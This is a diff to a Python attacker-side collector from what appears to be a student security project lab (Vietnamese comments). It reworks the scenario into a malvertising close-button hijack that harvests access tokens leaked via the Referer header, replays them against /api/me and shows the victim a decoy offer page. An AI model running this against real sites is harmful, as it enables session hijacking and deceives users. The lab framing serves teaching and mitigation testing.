@@ -1,9 +1,12 @@
 """KB3a — máy thu thập Referer phía tấn công (chạy trên Kali, docs/scenarios.md, docs/token-design.md §8).
 
-Vai trò trong kịch bản: trang nạn nhân /kb3a/ tải một ảnh từ máy này. Ở Before (TOKEN_IN_URL=on,
-Referrer-Policy: unsafe-url) trình duyệt gửi NGUYÊN URL nạn nhân — kèm ?access_token= — trong header
-Referer. Script in Referer nhận được, tách token, và (tùy chọn) phát lại vào GET /api/me để CHỨNG MINH
-token dùng được. Ở After token không lọt vào Referer nên không có gì để phát lại.
+Vai trò trong kịch bản (đổi theo góp ý GVHD tuần 9): trang bán hàng /kb3a/ bật một quảng cáo bên thứ ba;
+nạn nhân bấm "×" để đóng thì trình duyệt ĐIỀU HƯỚNG sang máy này (malvertising close-button hijack). Cú
+điều hướng là request cấp cao nhất nên trình duyệt gắn header Referer. Ở Before (TOKEN_IN_URL=on,
+Referrer-Policy: unsafe-url) Referer mang NGUYÊN URL nạn nhân — kèm ?access_token=. Script đọc Referer,
+tách token, và (tùy chọn) phát lại vào GET /api/me để CHỨNG MINH token dùng được, đồng thời trả về một
+trang HTML "ưu đãi" cho nạn nhân thấy. Ở After token không lọt vào Referer nên không có gì để phát lại.
+Proxy trình duyệt nạn nhân qua Burp để thấy rõ request điều hướng này và header Referer.
 
 Chỉ dùng trong lab của đồ án (mạng cô lập, tài khoản tự tạo). Chỉ thư viện chuẩn, không cài gì thêm.
 
@@ -30,11 +33,22 @@ import urllib.parse
 import urllib.request
 from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
 
-# PNG 1×1 trong suốt: ảnh "mồi" trả cho trình duyệt nạn nhân.
+# PNG 1×1 trong suốt: giữ lại cho ai còn tải ảnh (tương thích ngược / test).
 PIXEL = bytes.fromhex(
     "89504e470d0a1a0a0000000d49484452000000010000000108060000001f15c4"
     "890000000d49444154789c6360000002000154a24f5f0000000049454e44ae426082"
 )
+
+# Trang HTML trả cho nạn nhân sau khi bấm × (cú điều hướng mang Referer). Trông vô hại như một landing ưu đãi.
+LANDING_HTML = (
+    "<!doctype html><html lang=vi><head><meta charset=utf-8>"
+    "<title>Ưu đãi Mini Shop</title></head><body style='font-family:system-ui;max-width:560px;"
+    "margin:60px auto;text-align:center'>"
+    "<h1>🎁 Cảm ơn bạn đã quan tâm!</h1>"
+    "<p>Mã ưu đãi sẽ được gửi tới bạn trong giây lát.</p>"
+    "<p style='color:#888;font-size:.85rem'>(Trang trình diễn KB3a — máy thu thập của kẻ tấn công)</p>"
+    "</body></html>"
+).encode("utf-8")
 
 
 def extract_token(referer: str) -> str | None:
@@ -69,11 +83,15 @@ class Handler(BaseHTTPRequestHandler):
             print(f"    >>> LẤY ĐƯỢC access_token: {masked}")
             if self.target:
                 print(f"    {replay(self.target, token, self.insecure)}")
+        if self.path.split("?", 1)[0].endswith(".png"):
+            body, ctype = PIXEL, "image/png"
+        else:
+            body, ctype = LANDING_HTML, "text/html; charset=utf-8"
         self.send_response(200)
-        self.send_header("Content-Type", "image/png")
-        self.send_header("Content-Length", str(len(PIXEL)))
+        self.send_header("Content-Type", ctype)
+        self.send_header("Content-Length", str(len(body)))
         self.end_headers()
-        self.wfile.write(PIXEL)
+        self.wfile.write(body)
 
     def log_message(self, *args: object) -> None:  # tắt log mặc định, đã in ở trên
         pass
